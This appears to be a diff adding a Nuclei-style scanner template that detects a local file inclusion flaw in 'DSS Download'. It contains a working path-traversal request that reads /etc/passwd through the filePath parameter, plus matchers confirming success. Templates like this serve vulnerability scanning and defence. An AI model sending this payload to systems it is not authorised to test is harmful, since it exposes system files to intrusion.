@@ -1,0 +1,30 @@
+id: dss-download-fileread
+name: DSS Download - Local File Inclusion
+author: ritikchaddha
+severity: high
+description: DSS Download is vulnerable to local file inclusion.
+tags:
+- lfi
+- dss
+- lfr
+- vuln
+- nuclei
+info:
+  cwe-id: CWE-22
+  cvss-score: 7.5
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /portal/attachment_downloadByUrlAtt.action?filePath=file:///etc/passwd
+  redirects: true
+  max-redirects: 2
+  matchers-condition: and
+  matchers:
+  - type: regex
+    regex:
+    - (?-ms:root:[x*]:0:0:)
+  - type: status
+    status:
+    - 200
